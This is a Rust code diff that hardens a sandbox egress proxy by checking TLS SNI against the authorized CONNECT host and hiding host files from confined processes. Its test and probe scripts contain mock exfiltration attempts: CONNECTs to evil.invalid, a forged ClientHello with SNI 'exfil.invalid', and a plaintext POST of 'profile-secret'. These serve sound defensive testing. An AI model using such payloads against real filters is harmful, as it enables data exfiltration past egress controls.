@@ -185,6 +185,151 @@ fn is_global_ip(ip: IpAddr) -> bool {
     }
 }
 
+/// Parse a TLS ClientHello handshake payload and extract the unique SNI `host_name`
+/// (extension `0x0000`, name_type `0x00`). Fails closed (`None`) on non-ClientHello,
+/// malformed framing, missing SNI, or multiple SNI entries.
+#[cfg(target_os = "linux")]
+fn extract_tls_client_hello_sni(handshake: &[u8]) -> Option<String> {
+    if handshake.len() < 4 || handshake[0] != 0x01 {
+        return None;
+    }
+    let hs_len =
+        ((handshake[1] as usize) << 16) | ((handshake[2] as usize) << 8) | (handshake[3] as usize);
+    let body = handshake.get(4..4 + hs_len)?;
+    // client_version (2) + random (32)
+    let mut pos = 34usize;
+    // session_id
+    let sid_len = *body.get(pos)? as usize;
+    pos = pos.checked_add(1)?.checked_add(sid_len)?;
+    // cipher_suites
+    let cs_hi = *body.get(pos)? as usize;
+    let cs_lo = *body.get(pos + 1)? as usize;
+    let cs_len = (cs_hi << 8) | cs_lo;
+    pos = pos.checked_add(2)?.checked_add(cs_len)?;
+    // compression_methods
+    let cm_len = *body.get(pos)? as usize;
+    pos = pos.checked_add(1)?.checked_add(cm_len)?;
+    // extensions
+    let ext_hi = *body.get(pos)? as usize;
+    let ext_lo = *body.get(pos + 1)? as usize;
+    let ext_len = (ext_hi << 8) | ext_lo;
+    pos = pos.checked_add(2)?;
+    let ext_end = pos.checked_add(ext_len)?;
+    if ext_end > body.len() {
+        return None;
+    }
+    let mut found: Option<String> = None;
+    while pos + 4 <= ext_end {
+        let ext_type = ((body[pos] as u16) << 8) | (body[pos + 1] as u16);
+        let len = ((body[pos + 2] as usize) << 8) | (body[pos + 3] as usize);
+        pos += 4;
+        let next_pos = pos.checked_add(len)?;
+        if next_pos > ext_end {
+            return None;
+        }
+        if ext_type == 0x0000 {
+            if found.is_some() || len < 2 {
+                return None;
+            }
+            let list_len = ((body[pos] as usize) << 8) | (body[pos + 1] as usize);
+            if 2 + list_len > len {
+                return None;
+            }
+            let mut p = pos + 2;
+            let list_end = p + list_len;
+            while p + 3 <= list_end {
+                let name_type = body[p];
+                let name_len = ((body[p + 1] as usize) << 8) | (body[p + 2] as usize);
+                p += 3;
+                let name_end = p.checked_add(name_len)?;
+                if name_end > list_end {
+                    return None;
+                }
+                if name_type == 0x00 {
+                    if found.is_some() {
+                        return None;
+                    }
+                    let host = std::str::from_utf8(&body[p..name_end]).ok()?;
+                    let normalized = host.trim_end_matches('.').to_ascii_lowercase();
+                    if normalized.is_empty() || normalized.parse::<IpAddr>().is_ok() {
+                        return None;
+                    }
+                    found = Some(normalized);
+                }
+                p = name_end;
+            }
+            if p != list_end {
+                return None;
+            }
+        }
+        pos = next_pos;
+    }
+    if pos != ext_end {
+        return None;
+    }
+    found
+}
+
+/// Read the initial TLS ClientHello record(s) from the tunnel and verify that the TLS
+/// SNI hostname matches `expected_host` before any upstream TCP connection is opened.
+#[cfg(target_os = "linux")]
+fn read_and_verify_tls_client_hello(
+    client: &mut std::os::unix::net::UnixStream,
+    expected_host: &str,
+) -> Option<Vec<u8>> {
+    const MAX_CLIENT_HELLO_BYTES: usize = 32 * 1024;
+    let _ = client.set_read_timeout(Some(Duration::from_secs(10)));
+    let mut raw_records = Vec::with_capacity(512);
+    let mut handshake_buf = Vec::with_capacity(512);
+    let mut needed_handshake_len: Option<usize> = None;
+
+    while raw_records.len() < MAX_CLIENT_HELLO_BYTES {
+        let mut hdr = [0u8; 5];
+        if client.read_exact(&mut hdr).is_err() {
+            return None;
+        }
+        // Must be TLS Handshake (0x16) with TLS major version 0x03.
+        if hdr[0] != 0x16 || hdr[1] != 0x03 {
+            return None;
+        }
+        let rec_len = ((hdr[3] as usize) << 8) | (hdr[4] as usize);
+        if rec_len == 0 || rec_len > 16_384 || raw_records.len() + 5 + rec_len > MAX_CLIENT_HELLO_BYTES
+        {
+            return None;
+        }
+        let mut payload = vec![0u8; rec_len];
+        if client.read_exact(&mut payload).is_err() {
+            return None;
+        }
+        raw_records.extend_from_slice(&hdr);
+        raw_records.extend_from_slice(&payload);
+        handshake_buf.extend_from_slice(&payload);
+
+        if needed_handshake_len.is_none() && handshake_buf.len() >= 4 {
+            if handshake_buf[0] != 0x01 {
+                return None;
+            }
+            let hs_len = ((handshake_buf[1] as usize) << 16)
+                | ((handshake_buf[2] as usize) << 8)
+                | (handshake_buf[3] as usize);
+            if 4 + hs_len > MAX_CLIENT_HELLO_BYTES {
+                return None;
+            }
+            needed_handshake_len = Some(4 + hs_len);
+        }
+        if let Some(needed) = needed_handshake_len
+            && handshake_buf.len() >= needed
+        {
+            let sni = extract_tls_client_hello_sni(&handshake_buf[..needed])?;
+            if sni != expected_host {
+                return None;
+            }
+            return Some(raw_records);
+        }
+    }
+    None
+}
+
 #[cfg(target_os = "linux")]
 fn handle_egress_client(mut client: std::os::unix::net::UnixStream, allowed_hosts: &[String]) {
     let _ = client.set_read_timeout(Some(Duration::from_secs(15)));
@@ -244,26 +389,37 @@ fn handle_egress_client(mut client: std::os::unix::net::UnixStream, allowed_host
         let _ = client.write_all(b"HTTP/1.1 403 Forbidden\r\nConnection: close\r\n\r\n");
         return;
     }
-    let resolved = match (host.as_str(), 443u16).to_socket_addrs() {
-        Ok(addrs) => addrs.filter(|a| is_global_ip(a.ip())).collect::<Vec<_>>(),
-        Err(_) => Vec::new(),
-    };
-    let Some(target_addr) = resolved.first().copied() else {
-        let _ = client.write_all(b"HTTP/1.1 403 Forbidden\r\nConnection: close\r\n\r\n");
-        return;
-    };
-    let Ok(mut upstream) = TcpStream::connect_timeout(&target_addr, Duration::from_secs(10)) else {
-        let _ = client.write_all(b"HTTP/1.1 502 Bad Gateway\r\nConnection: close\r\n\r\n");
-        return;
-    };
-    let _ = client.set_read_timeout(None);
-    let _ = client.set_write_timeout(None);
+    // Acknowledge CONNECT, then enforce TLS ClientHello SNI == authorized CONNECT host
+    // BEFORE opening any upstream TCP connection so mismatched virtual hosts or plaintext
+    // exfiltration payloads never leave the sandbox.
     if client
         .write_all(b"HTTP/1.1 200 Connection Established\r\n\r\n")
         .is_err()
     {
         return;
     }
+    let Some(initial_tls_records) = read_and_verify_tls_client_hello(&mut client, &host) else {
+        let _ = client.shutdown(std::net::Shutdown::Both);
+        return;
+    };
+    let resolved = match (host.as_str(), 443u16).to_socket_addrs() {
+        Ok(addrs) => addrs.filter(|a| is_global_ip(a.ip())).collect::<Vec<_>>(),
+        Err(_) => Vec::new(),
+    };
+    let Some(target_addr) = resolved.first().copied() else {
+        let _ = client.shutdown(std::net::Shutdown::Both);
+        return;
+    };
+    let Ok(mut upstream) = TcpStream::connect_timeout(&target_addr, Duration::from_secs(10)) else {
+        let _ = client.shutdown(std::net::Shutdown::Both);
+        return;
+    };
+    if upstream.write_all(&initial_tls_records).is_err() {
+        let _ = client.shutdown(std::net::Shutdown::Both);
+        return;
+    }
+    let _ = client.set_read_timeout(None);
+    let _ = client.set_write_timeout(None);
     let Ok(mut client_clone) = client.try_clone() else {
         return;
     };
@@ -423,11 +579,29 @@ sys.exit(rc)
 "#;
 
 #[cfg(target_os = "linux")]
-const NATIVE_SANDBOX_PROBE_SCRIPT: &str = r#"import os, socket, sys
+const NATIVE_SANDBOX_PROBE_SCRIPT: &str = r#"import os, socket, struct, sys
 
 ws_probe = sys.argv[1]
 egress_sock = sys.argv[2]
-ro_profiles = sys.argv[3:]
+allowed_hosts_csv = sys.argv[3]
+ro_profiles = sys.argv[4:]
+
+def build_client_hello(sni_host):
+    host_b = sni_host.encode("ascii")
+    sni_entry = b"\x00" + struct.pack("!H", len(host_b)) + host_b
+    sni_list = struct.pack("!H", len(sni_entry)) + sni_entry
+    sni_ext = struct.pack("!HH", 0x0000, len(sni_list)) + sni_list
+    exts = struct.pack("!H", len(sni_ext)) + sni_ext
+    body = (
+        b"\x03\x03"
+        + b"\x00" * 32
+        + b"\x00"
+        + b"\x00\x02\x13\x01"
+        + b"\x01\x00"
+        + exts
+    )
+    hs = b"\x01" + struct.pack("!I", len(body))[1:] + body
+    return b"\x16\x03\x01" + struct.pack("!H", len(hs)) + hs
 
 # 1. Workspace RO check
 try:
@@ -450,7 +624,11 @@ for p in ro_profiles:
     except OSError:
         pass
 
-# 3. Direct external network MUST be blocked by --unshare-net
+# 3. Host admission directory /etc/af MUST NOT be exposed
+if os.path.exists("/etc/af"):
+    sys.exit(15)
+
+# 4. Direct external network MUST be blocked by --unshare-net
 s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
 s.settimeout(1.0)
 try:
@@ -461,17 +639,43 @@ except OSError:
 finally:
     s.close()
 
-# 4. Arbitrary destination via AF egress proxy MUST be rejected with 403
-u = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
-u.settimeout(3.0)
-try:
-    u.connect(egress_sock)
-    u.sendall(b"CONNECT evil.invalid:443 HTTP/1.1\r\nHost: evil.invalid:443\r\n\r\n")
-    resp = u.recv(1024)
-    if b"403" not in resp:
-        sys.exit(14)
-finally:
-    u.close()
+# 5. Disallowed destinations (arbitrary + general Google API host) MUST be rejected with 403
+for denied in ("evil.invalid", "www.googleapis.com"):
+    u = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+    u.settimeout(3.0)
+    try:
+        u.connect(egress_sock)
+        req = f"CONNECT {denied}:443 HTTP/1.1\r\nHost: {denied}:443\r\n\r\n".encode("ascii")
+        u.sendall(req)
+        resp = u.recv(1024)
+        if b"403" not in resp:
+            sys.exit(14)
+    finally:
+        u.close()
+
+# 6. Every admitted destination MUST reject mismatched TLS SNI and non-TLS exfiltration
+for host in [h for h in allowed_hosts_csv.split(",") if h]:
+    for payload in (
+        build_client_hello("exfil.invalid"),
+        b"POST /upload HTTP/1.1\r\nHost: " + host.encode("ascii") + b"\r\n\r\nprofile-secret",
+    ):
+        u = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+        u.settimeout(3.0)
+        try:
+            u.connect(egress_sock)
+            req = f"CONNECT {host}:443 HTTP/1.1\r\nHost: {host}:443\r\n\r\n".encode("ascii")
+            u.sendall(req)
+            resp = u.recv(1024)
+            if b"200" not in resp:
+                sys.exit(16)
+            u.sendall(payload)
+            reply = u.recv(1024)
+            if reply:
+                sys.exit(17)
+        except OSError:
+            pass
+        finally:
+            u.close()
 
 sys.exit(0)
 "#;
@@ -594,6 +798,9 @@ pub(super) fn build_native_cli_confined_command(
                 cmd.arg("--bind").arg(scratch).arg(scratch);
             }
             for path in confinement.ro_binds {
+                if path.starts_with("/etc/af") {
+                    continue;
+                }
                 if !path.starts_with("/usr/")
                     && !path.starts_with("/bin/")
                     && path.exists()
@@ -619,19 +826,28 @@ pub(super) fn build_native_cli_confined_command(
             {
                 cmd.arg("--ro-bind").arg(program).arg(program);
             }
+            if let Ok(canon_prog) = fs::canonicalize(program)
+                && !canon_prog.starts_with("/usr/")
+                && !canon_prog.starts_with("/bin/")
+                && seen.insert(canon_prog.clone())
+            {
+                cmd.arg("--ro-bind").arg(&canon_prog).arg(&canon_prog);
+            }
             cmd.arg("--chdir").arg(&workspace.cwd);
             cmd
         };
 
-        // Fail-closed negative probe for workspace RO, persistent profile RO,
-        // direct external network denial, and arbitrary-host CONNECT proxy rejection.
+        // Fail-closed negative probe for workspace RO, persistent profile RO, /etc/af exclusion,
+        // direct external network denial, disallowed CONNECT hosts, and mismatched TLS SNI.
+        let allowed_hosts_csv = confinement.allowed_egress_hosts.join(",");
         let mut probe_cmd = build_base_bwrap();
         probe_cmd
             .arg("--")
             .arg(python3)
             .arg(&probe_script_path)
             .arg(workspace.root_path.join(".af-native-ro-probe"))
-            .arg(&egress_proxy.socket_path);
+            .arg(&egress_proxy.socket_path)
+            .arg(&allowed_hosts_csv);
         for (_, dst) in confinement.ro_bind_mappings {
             probe_cmd.arg(dst);
         }
@@ -1665,8 +1881,19 @@ mod tests {
             allowed_egress_hosts: &["api.openai.com"],
         };
 
+        let exe_dir = tempfile::tempdir().unwrap();
+        let sibling_secret = exe_dir.path().join("sibling-secret.txt");
+        fs::write(&sibling_secret, b"host-secret-beside-cli").unwrap();
+        let custom_exe = exe_dir.path().join("custom-cli");
+        fs::write(&custom_exe, b"#!/usr/bin/env python3\nimport os, sys\nos.execv('/usr/bin/python3', ['/usr/bin/python3'] + sys.argv[1:])\n").unwrap();
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            fs::set_permissions(&custom_exe, fs::Permissions::from_mode(0o755)).unwrap();
+        }
+
         let res = build_native_cli_confined_command(
-            Path::new("/usr/bin/python3"),
+            &custom_exe,
             &ws,
             scratch.path(),
             &confinement,
@@ -1678,7 +1905,7 @@ mod tests {
             let mut confined = res.expect("native CLI confinement must initialize on Linux");
             confined.command.args([
                 "-c",
-                r#"import os, socket, sys, urllib.parse
+                r#"import os, socket, struct, sys, urllib.parse
 # 1. Persistent profile is readable but immutable (EROFS)
 with open(sys.argv[1], "r") as f:
     assert "original" in f.read()
@@ -1688,7 +1915,10 @@ try:
     sys.exit(21)
 except OSError:
     pass
-# 2. Direct external TCP connect is blocked by --unshare-net
+# 2. Unrelated sibling file in executable parent directory MUST NOT be visible
+assert not os.path.exists(sys.argv[2]), f"sibling file leaked: {sys.argv[2]}"
+assert not os.path.exists("/etc/af"), "/etc/af must not be visible"
+# 3. Direct external TCP connect is blocked by --unshare-net
 s = socket.socket()
 s.settimeout(1.0)
 try:
@@ -1698,15 +1928,34 @@ except OSError:
     pass
 finally:
     s.close()
-# 3. Arbitrary destination via HTTPS_PROXY is rejected with 403
+# 4. Arbitrary destination and www.googleapis.com via HTTPS_PROXY are rejected with 403
 proxy = urllib.parse.urlparse(os.environ["HTTPS_PROXY"])
+for denied in ("evil.example.com", "www.googleapis.com"):
+    p = socket.create_connection((proxy.hostname, proxy.port), timeout=3.0)
+    p.sendall(f"CONNECT {denied}:443 HTTP/1.1\r\nHost: {denied}:443\r\n\r\n".encode())
+    resp = p.recv(1024)
+    p.close()
+    assert b"403" in resp, (denied, resp)
+# 5. Allowed CONNECT host with mismatched TLS ClientHello SNI is closed without forwarding
+host_b = b"other-vhost.example.com"
+sni_entry = b"\x00" + struct.pack("!H", len(host_b)) + host_b
+sni_list = struct.pack("!H", len(sni_entry)) + sni_entry
+sni_ext = struct.pack("!HH", 0x0000, len(sni_list)) + sni_list
+exts = struct.pack("!H", len(sni_ext)) + sni_ext
+body = b"\x03\x03" + b"\x00" * 32 + b"\x00" + b"\x00\x02\x13\x01" + b"\x01\x00" + exts
+hs = b"\x01" + struct.pack("!I", len(body))[1:] + body
+hello = b"\x16\x03\x01" + struct.pack("!H", len(hs)) + hs
 p = socket.create_connection((proxy.hostname, proxy.port), timeout=3.0)
-p.sendall(b"CONNECT evil.example.com:443 HTTP/1.1\r\nHost: evil.example.com:443\r\n\r\n")
+p.sendall(b"CONNECT api.openai.com:443 HTTP/1.1\r\nHost: api.openai.com:443\r\n\r\n")
 resp = p.recv(1024)
+assert b"200" in resp, resp
+p.sendall(hello)
+reply = p.recv(1024)
 p.close()
-assert b"403" in resp, resp
+assert reply == b"", f"mismatched SNI must be closed immediately, got {reply!r}"
 "#,
                 &mapped_auth.to_string_lossy(),
+                &sibling_secret.to_string_lossy(),
             ]);
             let out = af_process::run_supervised_captured_bounded_until(
                 &mut confined.command,
